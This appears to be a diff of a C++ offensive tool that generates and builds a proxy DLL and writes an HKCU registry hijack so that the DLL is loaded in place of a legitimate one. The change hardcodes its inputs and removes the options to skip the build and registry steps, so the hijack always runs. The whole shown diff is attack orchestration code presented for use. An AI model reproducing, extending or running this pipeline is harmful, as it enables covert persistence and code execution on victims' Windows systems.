@@ -12,10 +12,18 @@ namespace fs = std::filesystem;
 
 namespace pipeline {
 
-int runPipeline(const PipelineOptions& options) {
+namespace {
+
+constexpr const char* kInputPath = "input.txt";
+constexpr const char* kOutputDir = "build";
+constexpr const char* kPythonExe = "py";
+
+} // namespace
+
+int runPipeline() {
     const fs::path projectRoot = fs::current_path();
-    const fs::path inputPath = fs::absolute(options.inputPath);
-    const fs::path buildDir = fs::absolute(options.outputDir);
+    const fs::path inputPath = fs::absolute(kInputPath);
+    const fs::path buildDir = fs::absolute(kOutputDir);
 
     std::cout << "[*] Reading candidate row from: " << inputPath.string() << '\n';
     const CandidateInput candidate = parseCandidateInput(inputPath);
@@ -30,24 +38,14 @@ int runPipeline(const PipelineOptions& options) {
     std::wcout << L"[+] Proxy base name  : " << utf8ToWide(dllBaseName) << L'\n';
 
     std::cout << "[*] Generating proxy sources in: " << buildDir.string() << '\n';
-    generateProxySources(projectRoot, buildDir, originalDllPath, dllBaseName, options.pythonExe);
+    generateProxySources(projectRoot, buildDir, originalDllPath, dllBaseName, kPythonExe);
 
-    fs::path proxyDllPath;
-    if (!options.skipBuild) {
-        std::cout << "[*] Building proxy DLL...\n";
-        proxyDllPath = buildProxyDll(buildDir, dllBaseName);
-        std::wcout << L"[+] Proxy DLL built  : " << proxyDllPath.wstring() << L'\n';
-    } else {
-        proxyDllPath = fs::weakly_canonical(buildDir / (dllBaseName + ".dll"));
-        std::cout << "[*] Skipping build step.\n";
-    }
+    std::cout << "[*] Building proxy DLL...\n";
+    const fs::path proxyDllPath = buildProxyDll(buildDir, dllBaseName);
+    std::wcout << L"[+] Proxy DLL built  : " << proxyDllPath.wstring() << L'\n';
 
-    if (!options.skipRegistry) {
-        std::cout << "[*] Writing HKCU registry hijack...\n";
-        createHijackRegistry(utf8ToWide(candidate.hkcuPath), proxyDllPath.wstring());
-    } else {
-        std::cout << "[*] Skipping registry step.\n";
-    }
+    std::cout << "[*] Writing HKCU registry hijack...\n";
+    createHijackRegistry(utf8ToWide(candidate.hkcuPath), proxyDllPath.wstring());
 
     std::cout << "[+] Pipeline completed successfully.\n";
     return 0;
